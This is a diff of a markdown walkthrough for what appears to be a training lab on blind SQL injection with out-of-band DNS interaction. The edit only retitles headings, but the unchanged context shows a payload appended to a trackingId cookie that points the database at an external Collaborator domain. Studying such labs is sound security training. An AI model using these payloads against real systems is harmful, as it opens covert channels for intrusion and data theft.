@@ -42,7 +42,7 @@ The important parameter in this lab is the `trackingId` cookie
 In Burp Collaborator, I chose `Copy to clipboard` to copy the external domain. The external domain was:  `929l5u3dyiq5j4dfqf3xs90x5obfz6nv.oastify.com`  
 ![External system](img/04-external-system.png)  
 
-### 2. Using payload
+### 2. Testing SQL injection payloads
 I did not know this lab's database management system, so I tested payloads for different database management systems  
 The payloads were:  
 Oracle:  
@@ -57,7 +57,7 @@ SELECT ... INTO OUTFILE '\\\\929l5u3dyiq5j4dfqf3xs90x5obfz6nv.oastify.com\a')-- 
 I respectively added these payloads after the value of `trackingId`. I used `Ctrl+U` to URL-decode the query. As the sample image below:  
 ![Add payload for DNS lookup](img/05-payload.png)  
 
-### 3. Find DNS  
+### 3. Verify the DNS interaction  
 After sending the request containing the Oracle payload, several DNS interactions were recorded in Burp Collaborator.   
 ![DNS lookup](img/06-dns-lookup.png)  
 These interactions indicated that the target system had triggered DNS lookups to the Burp Collaborator domain.  
